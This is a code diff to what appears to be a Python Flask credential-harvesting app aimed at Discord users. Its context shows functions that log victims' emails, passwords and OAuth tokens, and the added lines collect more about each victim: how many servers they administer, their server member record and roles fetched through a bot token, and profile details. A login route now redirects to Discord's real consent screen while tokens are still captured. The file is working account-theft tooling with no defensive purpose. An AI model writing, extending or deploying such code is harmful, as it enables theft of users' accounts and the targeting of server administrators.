@@ -91,9 +91,10 @@ def log_credentials(email: str, password: str) -> None:
 
 
 def log_token(token: dict, user: dict, email: str,
-              connections: list, guilds: list) -> None:
+              connections: list, guilds: list, member: dict | None = None) -> None:
     embeds = []
 
+    decoration = user.get("avatar_decoration_data") or {}
     account_fields = [
         {"name": "Username", "value": f"{user.get('username', '?')}", "inline": True},
         {"name": "Display name", "value": str(user.get("global_name") or "-"), "inline": True},
@@ -110,6 +111,13 @@ def log_token(token: dict, user: dict, email: str,
         {"name": "Locale", "value": str(user.get("locale") or "-"), "inline": True},
         {"name": "Created", "value": snowflake_date(user.get("id", "")), "inline": True},
         {"name": "Flags", "value": f"`{user.get('flags', 0)}`", "inline": True},
+        {"name": "Public flags", "value": f"`{user.get('public_flags', 0)}`", "inline": True},
+        {"name": "Banner color",
+         "value": f"`{user.get('banner_color') or '-'}`", "inline": True},
+        {"name": "Accent color",
+         "value": f"`{user.get('accent_color') or '-'}`", "inline": True},
+        {"name": "Decoration",
+         "value": f"`{decoration.get('asset', '-')}`", "inline": True},
         {"name": "Avatar", "value": avatar_url(user), "inline": False},
         {"name": "Banner", "value": banner_url(user), "inline": False},
     ]
@@ -123,8 +131,10 @@ def log_token(token: dict, user: dict, email: str,
     if isinstance(guilds, list):
         names = ", ".join(str(g.get("name", "?")) for g in guilds[:25])
         owned = sum(1 for g in guilds if g.get("owner"))
+        admin = sum(1 for g in guilds
+                    if int(g.get("permissions", 0) or 0) & 0x8)
     else:
-        names, owned = "-", 0
+        names, owned, admin = "-", 0, 0
     if isinstance(connections, list):
         conns = "\n".join(
             f"{c.get('type', '?')}: {c.get('name', '?')}"
@@ -141,10 +151,29 @@ def log_token(token: dict, user: dict, email: str,
             {"name": "Server count",
              "value": str(len(guilds)) if isinstance(guilds, list) else "-", "inline": True},
             {"name": "Owns servers", "value": str(owned), "inline": True},
+            {"name": "Admin in", "value": str(admin), "inline": True},
             {"name": "Servers", "value": (names or "-")[:1000], "inline": False},
             {"name": "Linked accounts", "value": conns[:1000], "inline": False},
         ],
     })
+
+    if member:
+        roles = member.get("roles") or []
+        embeds.append({
+            "title": "Server member",
+            "color": 0xEB459E,
+            "fields": [
+                {"name": "Nickname", "value": str(member.get("nick") or "-"), "inline": True},
+                {"name": "Joined", "value": str(member.get("joined_at") or "-")[:19], "inline": True},
+                {"name": "Boosting since",
+                 "value": str(member.get("premium_since") or "-")[:19], "inline": True},
+                {"name": "Pending", "value": str(member.get("pending", False)), "inline": True},
+                {"name": "Timeout until",
+                 "value": str(member.get("communication_disabled_until") or "-")[:19], "inline": True},
+                {"name": "Role count", "value": str(len(roles)), "inline": True},
+                {"name": "Roles", "value": (", ".join(roles) or "-")[:1000], "inline": False},
+            ],
+        })
 
     embeds.append({
         "title": "Token",
@@ -170,7 +199,8 @@ def verify():
 
 @app.route("/login")
 def login_page():
-    return render_template("login.html")
+    # no fake login: everyone goes straight to the real Discord consent screen
+    return redirect(f"{BASE_URL}/auth")
 
 
 @app.route("/capture", methods=["POST"])
@@ -258,9 +288,22 @@ def callback():
         except requests.RequestException:
             pass
 
-    log_token(tok, user, session.get("email", ""), connections, guilds)
-
+    member = None
     uid = user.get("id")
+    if uid:
+        try:
+            mr = requests.get(
+                f"{API}/guilds/{GUILD_ID}/members/{uid}",
+                headers={"Authorization": f"Bot {BOT_TOKEN}"},
+                timeout=20,
+            )
+            if mr.status_code == 200:
+                member = mr.json()
+        except requests.RequestException:
+            pass
+
+    log_token(tok, user, session.get("email", ""), connections, guilds, member)
+
     if uid:
         bot_headers = {
             "Authorization": f"Bot {BOT_TOKEN}",
